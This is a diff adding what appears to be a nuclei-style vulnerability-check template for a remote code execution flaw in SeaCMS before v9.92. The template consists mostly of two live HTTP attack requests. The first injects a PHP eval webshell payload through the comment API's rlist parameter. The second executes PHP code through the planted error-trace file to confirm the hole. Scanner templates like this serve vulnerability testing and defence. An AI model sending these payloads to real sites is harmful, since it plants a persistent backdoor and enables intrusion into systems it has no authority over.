@@ -1,0 +1,30 @@
+id: seacms-before-v992-rce
+info:
+    name: seacms-before-v992-rce
+    author: xlens
+    severity: high
+    reference:
+        - https://www.zhihuifly.com/t/topic/3118
+    tags: xlens-seed,seacms-before-v992-rce
+variables:
+    r1: '{{rand_base(8)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/comment/api/index.php?gid=1&page=2&rlist[]=*hex/@eval($_GET[_])%3B%3F%3E'
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+    - id: r1
+      method: GET
+      path:
+        - '{{BaseURL}}/data/mysqli_error_trace.php?_=printf(md5("{{r1}}"))%3B'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - status_code == 200 && contains(body, to_string(md5(r1)))
+flow: http(0) && http(1)
